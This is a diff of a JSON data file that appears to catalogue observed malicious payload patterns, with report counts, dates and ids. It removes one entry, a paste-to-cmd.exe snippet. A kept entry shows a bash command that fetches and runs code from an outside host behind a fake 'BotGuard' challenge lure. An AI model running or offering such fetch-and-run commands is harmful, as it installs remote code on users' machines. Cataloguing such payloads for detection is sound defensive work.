@@ -826,19 +826,6 @@
     ]
   },
   {
-    "Pattern": "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell...",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-26T11:09:20.516000+00:00",
-    "LastSeen": "2026-11-26T11:09:20.516000+00:00",
-    "ReportIds": [
-      "cmwxg9tj90et40oml99nbobpa"
-    ],
-    "PayloadExamples": [
-      "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell..."
-    ]
-  },
-  {
     "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
